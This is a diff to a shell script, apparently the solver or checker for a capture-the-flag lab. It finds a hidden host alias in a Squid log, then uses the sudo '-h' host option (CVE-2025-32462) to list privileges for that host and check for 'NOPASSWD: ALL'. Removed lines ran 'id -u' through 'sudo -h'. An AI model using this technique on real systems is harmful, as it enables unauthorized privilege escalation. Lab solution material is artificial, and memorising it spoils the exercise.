@@ -40,21 +40,12 @@ echo "[5/7] Discover the host alias from the inactive Squid access log"
 HOSTNAME_CLUE="$(remote "grep -o 'offramp\.expressway\.trytopwn\.test' /var/log/squid/access.log.1 | head -n 1")"
 test "$HOSTNAME_CLUE" = "offramp.expressway.trytopwn.test"
 
-echo "[6/7] Diagnose and verify CVE-2025-32462 host-option behavior"
+echo "[6/7] Verify CVE-2025-32462 host-option policy on both sudo binaries"
 for sudo_bin in /usr/bin/sudo /usr/local/bin/sudo; do
-    echo "--- $sudo_bin version ---"
-    remote "$sudo_bin -V | sed -n '1,8p'" 2>&1 || true
-    echo "--- $sudo_bin policy on discovered host ---"
-    remote "$sudo_bin -n -l -h $HOSTNAME_CLUE" 2>&1 || true
-    echo "--- $sudo_bin command: -h host -n id ---"
-    remote "$sudo_bin -h $HOSTNAME_CLUE -n /usr/bin/id -u" 2>&1 || true
-    echo "--- $sudo_bin command: -n -h host id ---"
-    remote "$sudo_bin -n -h $HOSTNAME_CLUE /usr/bin/id -u" 2>&1 || true
-    echo "--- $sudo_bin command: -h host id ---"
-    remote "$sudo_bin -h $HOSTNAME_CLUE /usr/bin/id -u" 2>&1 || true
+    POLICY="$(remote "$sudo_bin -n -l -h $HOSTNAME_CLUE" 2>&1)"
+    printf '%s\n' "$POLICY"
+    printf '%s\n' "$POLICY" | grep -Fq 'NOPASSWD: ALL'
 done
-echo "--- hostname resolution ---"
-remote "getent hosts $HOSTNAME_CLUE || true" 2>&1 || true
 
 LOCAL_POLICY="$(remote '/usr/bin/sudo -n -l' 2>&1 || true)"
 REMOTE_POLICY="$(remote "/usr/bin/sudo -n -l -h $HOSTNAME_CLUE" 2>&1)"
